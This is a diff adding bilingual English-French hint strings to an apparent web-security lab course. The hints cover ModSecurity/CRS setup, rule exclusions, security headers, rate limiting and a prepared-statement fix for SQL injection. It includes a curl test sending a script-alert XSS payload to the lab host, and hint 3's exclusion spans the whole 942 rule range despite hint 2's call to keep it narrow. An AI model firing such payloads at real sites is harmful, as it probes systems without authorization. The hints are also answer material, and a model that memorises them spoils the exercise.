+- `a2enmod security2` both loads the module and (on this image) includes the CRS; follow it with
+  `systemctl reload apache2`.
+- set `SecRuleEngine` in `{conf}`: start at `DetectionOnly` (watch the audit log), then set it to `On`.
+- test from `attacker` with `--connect-to` so the Host header stays `{domain}` while you reach the
+  WAF at `{waf}`: an SQL injection and an XSS must return 403, the home page 200.
+- a config error keeps Apache from starting; `apache2ctl configtest` names it and
+  `systemctl status apache2` shows whether it is down.
+""":
+        """
+**Indice 2.**
+
+- `a2enmod security2` charge le module et (sur cette image) inclut le CRS ; faites suivre de
+  `systemctl reload apache2`.
+- réglez `SecRuleEngine` dans `{conf}` : commencez à `DetectionOnly` (surveillez le journal d'audit),
+  puis passez-le à `On`.
+- testez depuis `attacker` avec `--connect-to` pour que l'en-tête Host reste `{domain}` pendant que vous
+  atteignez le WAF à `{waf}` : une injection SQL et un XSS doivent renvoyer 403, la page d'accueil 200.
+- une erreur de config empêche Apache de démarrer ; `apache2ctl configtest` la nomme et
+  `systemctl status apache2` montre s'il est arrêté.
+""",
+    """
+**Hint 3.** On `waf`:
+
+```
+cp -n {recommended} {conf}
+sed -i 's/^SecRuleEngine .*/SecRuleEngine On/' {conf}
+a2enmod security2
+systemctl reload apache2 || systemctl restart apache2
+```
+
+then from `attacker`, read the status line of a benign and an attack request:
+
+```
+curl -si --connect-to ::{waf}: "http://{domain}/" | head -1
+curl -si --connect-to ::{waf}: "http://{domain}/search.php?q=<script>alert(1)</script>" | head -1
+```
+""":
+        """
+**Indice 3.** Sur `waf` :
+
+```
+cp -n {recommended} {conf}
+sed -i 's/^SecRuleEngine .*/SecRuleEngine On/' {conf}
+a2enmod security2
+systemctl reload apache2 || systemctl restart apache2
+```
+
+puis depuis `attacker`, lisez la ligne de statut d'une requête bénigne et d'une attaque :
+
+```
+curl -si --connect-to ::{waf}: "http://{domain}/" | head -1
+curl -si --connect-to ::{waf}: "http://{domain}/search.php?q=<script>alert(1)</script>" | head -1
+```
+""",
+    """
+**Hint 1.** Section @@ref:waf@@ lists the three `SecRuleEngine` modes and says which one logs without
+blocking.
+""":
+        """
+**Indice 1.** La section @@ref:waf@@ liste les trois modes `SecRuleEngine` et dit lequel journalise
+sans bloquer.
+""",
+    """
+**Hint 2.** The three modes are `Off`, `DetectionOnly` and `On`; one of them evaluates the rules and
+logs the matches but lets every request through — that is how you deploy a WAF the first time, before
+you turn on blocking.
+""":
+        """
+**Indice 2.** Les trois modes sont `Off`, `DetectionOnly` et `On` ; l'un d'eux évalue les règles et
+journalise les correspondances mais laisse passer toutes les requêtes — c'est ainsi qu'on déploie un
+WAF la première fois, avant d'activer le blocage.
+""",
+    """
+**Hint 3.** The mode is the middle option of the dropdown; it is the same word section @@ref:waf@@
+prints in bold for "logs what it would block, breaks nothing".
+""":
+        """
+**Indice 3.** Le mode est l'option du milieu de la liste déroulante ; c'est le mot que la section
+@@ref:waf@@ écrit en gras pour « journalise ce qu'il bloquerait, ne casse rien ».
+""",
+    """
+**Hint 1.** Where the value is read, never the value itself: the mode is named in section @@ref:waf@@
+as the one that logs without blocking; it is one of the dropdown's three options.
+""":
+        """
+**Indice 1.** Où se lit la valeur, jamais la valeur elle-même : le mode est nommé dans la section
+@@ref:waf@@ comme celui qui journalise sans bloquer ; c'est une des trois options de la liste
+déroulante.
+""",
+    """
+**Hint 1.** Section @@ref:exclusions@@ explains a false positive, reading the firing rule's `id` from
+the audit log (`{audit}`), and the narrow-exclusion directive
+`SecRuleUpdateTargetById <id> "!ARGS:<arg>"`.
+""":
+        """
+**Indice 1.** La section @@ref:exclusions@@ explique un faux positif, la lecture de l'`id` de la règle
+qui a déclenché dans le journal d'audit (`{audit}`), et la directive d'exclusion ciblée
+`SecRuleUpdateTargetById <id> "!ARGS:<arg>"`.
+""",
+    """
+**Hint 2.**
+
+- send the blocked search once, then read `{audit}`: the entry names the rule that fired by `id` (an
+  SQL-injection rule of the `942xxx` family).
+- exclude that one rule for the one argument of `search.php` only, not the whole category: put the
+  directive in `REQUEST-900-EXCLUSION-RULES-BEFORE-CRS.conf` of the CRS, then reload Apache.
+- check three things after: the legitimate search returns 200, an SQL injection to `book.php` still
+  403, an XSS still 403. Turning the engine off or dropping all of rule 942 would reopen the
+  injection — the exclusion must stay narrow.
+""":
+        """
+**Indice 2.**
+
+- envoyez une fois la recherche bloquée, puis lisez `{audit}` : l'entrée nomme la règle qui a déclenché
+  par son `id` (une règle d'injection SQL de la famille `942xxx`).
+- excluez cette seule règle pour le seul argument de `search.php`, pas toute la catégorie : mettez la
+  directive dans `REQUEST-900-EXCLUSION-RULES-BEFORE-CRS.conf` du CRS, puis rechargez Apache.
+- vérifiez trois choses ensuite : la recherche légitime renvoie 200, une injection SQL vers `book.php`
+  encore 403, un XSS encore 403. Désactiver le moteur ou abandonner toute la règle 942 rouvrirait
+  l'injection — l'exclusion doit rester ciblée.
+""",
+    """
+**Hint 3.** On `waf`, in `/etc/modsecurity/crs/REQUEST-900-EXCLUSION-RULES-BEFORE-CRS.conf`:
+
+```
+SecRuleUpdateTargetById 942100-942999 "!ARGS:q"
+```
+
+then `systemctl reload apache2`. From `attacker`, re-send the legitimate search, an SQL injection and
+an XSS through `{waf}` and read each status line (200, 403, 403).
+""":
+        """
+**Indice 3.** Sur `waf`, dans `/etc/modsecurity/crs/REQUEST-900-EXCLUSION-RULES-BEFORE-CRS.conf` :
+
+```
+SecRuleUpdateTargetById 942100-942999 "!ARGS:q"
+```
+
+puis `systemctl reload apache2`. Depuis `attacker`, renvoyez la recherche légitime, une injection SQL et
+un XSS à travers `{waf}` et lisez chaque ligne de statut (200, 403, 403).
+""",
+    """
+**Hint 1.** Section @@ref:hardening@@ lists the four response headers, the two cookie flags and the
+idea of rate-limiting the login; `mod_headers` sets headers (`Header always set ...`,
+`Header edit Set-Cookie ...`).
+""":
+        """
+**Indice 1.** La section @@ref:hardening@@ liste les quatre en-têtes de réponse, les deux attributs de
+cookie et l'idée de limiter en débit la connexion ; `mod_headers` pose les en-têtes
+(`Header always set ...`, `Header edit Set-Cookie ...`).
+""",
+    """
+**Hint 2.**
+
+- put the four `Header always set ...` lines and one
+  `Header edit Set-Cookie "^(.*)$" "$1; HttpOnly; SameSite=Strict"` in a `conf-available/*.conf`,
+  then `a2enmod headers` and `a2enconf`.
+- the cookie flags reach the response only because the login returns 200 (the `Set-Cookie` is then in
+  `headers_out`, where `edit` can act).
+- for the rate limit, load ModSecurity on `app` **without** the CRS (a `security2.conf` that includes
+  only `/etc/modsecurity/*.conf`), set `SecDataDir`, and add a rule that counts `POST /login.php` per
+  client address and denies with `status:429` past a few tries.
+- after adding the collection, **restart** Apache (not reload): ModSecurity makes its collection mutex
+  only at start (`Global mutex was not created` otherwise).
+""":
+        """
+**Indice 2.**
+
+- mettez les quatre lignes `Header always set ...` et un
+  `Header edit Set-Cookie "^(.*)$" "$1; HttpOnly; SameSite=Strict"` dans un `conf-available/*.conf`,
+  puis `a2enmod headers` et `a2enconf`.
+- les attributs de cookie n'atteignent la réponse que parce que la connexion renvoie 200 (le
+  `Set-Cookie` est alors dans `headers_out`, où `edit` peut agir).
+- pour la limitation, chargez ModSecurity sur `app` **sans** le CRS (un `security2.conf` qui n'inclut
+  que `/etc/modsecurity/*.conf`), réglez `SecDataDir`, et ajoutez une règle qui compte `POST /login.php`
+  par adresse cliente et refuse avec `status:429` au-delà de quelques essais.
+- après avoir ajouté la collection, **redémarrez** Apache (pas de rechargement) : ModSecurity ne crée
+  son mutex de collection qu'au démarrage (`Global mutex was not created` sinon).
+""",
+    """
+**Hint 3.** On `app`, a headers file (e.g. `/etc/apache2/conf-available/security-headers.conf`):
+
+```
+Header always set Content-Security-Policy "default-src 'self'"
+Header always set X-Frame-Options "DENY"
+Header always set X-Content-Type-Options "nosniff"
+Header always set Referrer-Policy "no-referrer"
+Header edit Set-Cookie "^(.*)$" "$1; HttpOnly; SameSite=Strict"
+```
+
+and a ModSecurity rule file that opens a per-address collection with `initcol`, counts
+`POST /login.php` with `setvar:ip.logins=+1` and `expirevar:ip.logins=60`, and a chained
+`deny,status:429` once `IP:LOGINS` passes 5; then `a2enmod headers security2` and
+`systemctl restart apache2`.
+""":
+        """
+**Indice 3.** Sur `app`, un fichier d'en-têtes (par ex. `/etc/apache2/conf-available/security-headers.conf`) :
+
+```
+Header always set Content-Security-Policy "default-src 'self'"
+Header always set X-Frame-Options "DENY"
+Header always set X-Content-Type-Options "nosniff"
+Header always set Referrer-Policy "no-referrer"
+Header edit Set-Cookie "^(.*)$" "$1; HttpOnly; SameSite=Strict"
+```
+
+et un fichier de règle ModSecurity qui ouvre une collection par adresse avec `initcol`, compte
+`POST /login.php` avec `setvar:ip.logins=+1` et `expirevar:ip.logins=60`, et un `deny,status:429`
+chaîné dès que `IP:LOGINS` dépasse 5 ; puis `a2enmod headers security2` et `systemctl restart apache2`.
+""",
+    """
+**Hint 1.** Section @@ref:fix@@ shows the prepared-statement form
+`$db->prepare('... WHERE id = ?')->execute([$id])` and why binding the value closes the injection.
+""":
+        """
+**Indice 1.** La section @@ref:fix@@ montre la forme de requête préparée
+`$db->prepare('... WHERE id = ?')->execute([$id])` et pourquoi lier la valeur ferme l'injection.
+""",
+    """
+**Hint 2.**
+
+- edit `{docroot}/book.php` on `app`; replace the piece that concatenates `$id` into the SQL with a
+  prepared statement that binds `$id` as a parameter.
+- keep the same columns in the `SELECT` so the page still shows the book; the file belongs to
+  `www-data`.
+- test: `book.php?id=1` still shows the book, and the UNION injection of part 2 now returns no extra
+  row (the key no longer leaks). PHP is read per request, so no reload is needed.
+""":
+        """
+**Indice 2.**
+
+- modifiez `{docroot}/book.php` sur `app` ; remplacez le morceau qui concatène `$id` dans le SQL par une
+  requête préparée qui lie `$id` comme paramètre.
+- gardez les mêmes colonnes dans le `SELECT` pour que la page affiche encore le livre ; le fichier
+  appartient à `www-data`.
+- testez : `book.php?id=1` affiche encore le livre, et l'injection UNION de la partie 2 ne renvoie plus
+  de ligne supplémentaire (la clé ne fuit plus). PHP est lu à chaque requête, donc aucun rechargement
+  n'est nécessaire.
+""",
+    """
+**Hint 3.** On `app`, in `{docroot}/book.php`, the query becomes:
+
+```
+$st = db()->prepare('SELECT id, title, author, price FROM books WHERE id = ?');
+$st->execute([$id]);
+```
+
+with no `" . $id` concatenation left anywhere in the file.
+""":
+        """
+**Indice 3.** Sur `app`, dans `{docroot}/book.php`, la requête devient :
+
+```
+$st = db()->prepare('SELECT id, title, author, price FROM books WHERE id = ?');
+$st->execute([$id]);
+```
+
+sans aucune concaténation `" . $id` nulle part dans le fichier.
+""",
     'Web application security: attacks and a WAF':
         'Sécurité des applications web : attaques et WAF',
     'Part 1: solution (the reconnaissance form)':
